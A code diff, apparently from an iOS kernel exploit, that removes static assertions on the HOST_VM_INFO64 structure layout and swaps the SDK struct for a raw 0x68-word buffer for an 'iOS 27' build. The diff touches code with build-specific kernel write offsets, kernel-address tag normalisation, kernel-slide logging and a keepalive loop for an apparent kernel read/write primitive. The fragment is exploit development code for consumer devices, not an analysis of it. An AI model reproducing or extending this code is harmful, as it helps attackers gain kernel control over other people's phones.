@@ -114,12 +114,11 @@ static const NSUInteger kMaxWriteValueLowOffsets[3] = {
     0x6aa8, 0x5cc8, 0x4ca0,
 };
 
-_Static_assert(sizeof(vm_statistics64_data_t) == 0x1a0,
-               "24B156 HOST_VM_INFO64 layout changed");
-_Static_assert(HOST_VM_INFO64_COUNT == 0x68,
-               "24B156 HOST_VM_INFO64 count changed");
-_Static_assert(HOST_EXTMOD_INFO64_COUNT == 0x0c,
-               "HOST_EXTMOD_INFO64 count changed");
+// The exact-build kernel uses the iOS 27 HOST_VM_INFO64 layout (0x68
+// 32-bit words). Older SDK headers expose fewer fields, so use the runtime
+// count explicitly and an opaque word buffer instead of the SDK struct.
+#undef HOST_VM_INFO64_COUNT
+#define HOST_VM_INFO64_COUNT 0x68
 
 static BOOL IsCanonicalKernelAddress(uint64_t address) {
     // Kernel MTE logical tags occupy bits 59:56. Normalize only that nibble
@@ -373,7 +372,7 @@ static NSData *HostVMInfo64Copy(NSUInteger calls,
                                 kern_return_t *lastReturn,
                                 mach_msg_type_number_t *lastCount) {
     if (calls == 0) calls = 1;
-    vm_statistics64_data_t stats = {0};
+    uint32_t stats[HOST_VM_INFO64_COUNT] = {0};
     kern_return_t kr = KERN_FAILURE;
     mach_msg_type_number_t count = 0;
     for (NSUInteger i = 0; i < calls; ++i) {
@@ -1863,7 +1862,7 @@ static void KSLideLogToContext(void *opaque, const char *message) {
         dispatch_group_async(keepalive,
                              dispatch_get_global_queue(
                                  QOS_CLASS_USER_INITIATED, 0), ^{
-            vm_statistics64_data_t stats;
+            uint32_t stats[HOST_VM_INFO64_COUNT];
             while (gKRWZeroRelayKeepalive) {
                 memset(&stats, 0, sizeof(stats));
                 mach_msg_type_number_t count = HOST_VM_INFO64_COUNT;
